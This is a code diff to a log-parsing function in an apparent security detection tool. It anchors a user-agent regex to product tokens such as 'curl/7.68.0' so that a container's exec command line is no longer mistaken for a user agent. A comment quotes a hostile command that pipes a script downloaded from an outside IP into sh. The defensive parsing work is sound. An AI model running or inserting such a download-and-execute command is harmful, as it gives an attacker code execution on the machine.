@@ -1782,7 +1782,19 @@ export function _extractDetectionFields(raw: string, msg: string): Record<string
   // merely declining to invent one.
   const ua = _kvMatch(text, ["User-Agent", "User_Agent", "UserAgent", "user_agent", "rawUserAgent"], "[^\"]{1,300}")
           ?? text.match(/cs\(User-Agent\)\s*[=:]\s*"([^"]{1,300})"/i)?.[1]
-          ?? text.match(/"([^"]*(?:Mozilla|curl|wget|python|Go-http|okhttp|axios|PostmanRuntime)[^"]{0,250})"\s*$/i)?.[1];
+          // Apache combined-log fallback: the LAST quoted token on the line.
+          // This used to accept any quoted string that CONTAINED one of these
+          // client names anywhere in it, which is a much weaker claim than it
+          // looks — a Docker line ending in
+          //   cmd="/bin/sh -c curl http://203.0.113.66/a.sh | sh"
+          // filed a container's exec command line as the request's user agent,
+          // so the one field naming a download-and-execute became a UA string
+          // and every UA-keyed rule saw a value that is not a client at all.
+          // Real agents are `Product/version`, and they START with the product
+          // token — anchoring there keeps `curl/7.68.0`, `Mozilla/5.0 (…)` and
+          // `python-requests/2.31.0` while refusing a sentence that merely
+          // mentions curl.
+          ?? text.match(/"((?:Mozilla|curl|Wget|python-requests|python-urllib|Go-http-client|okhttp|axios|PostmanRuntime|Java|Apache-HttpClient)\/[^"]{0,250})"\s*$/i)?.[1];
   if (ua) out.userAgent = ua.trim().slice(0, 300);
   // File name / path.
   const fn = _kvMatch(text, ["FileName", "file_name", "filename"], "[^\",;\\s]{1,300}");
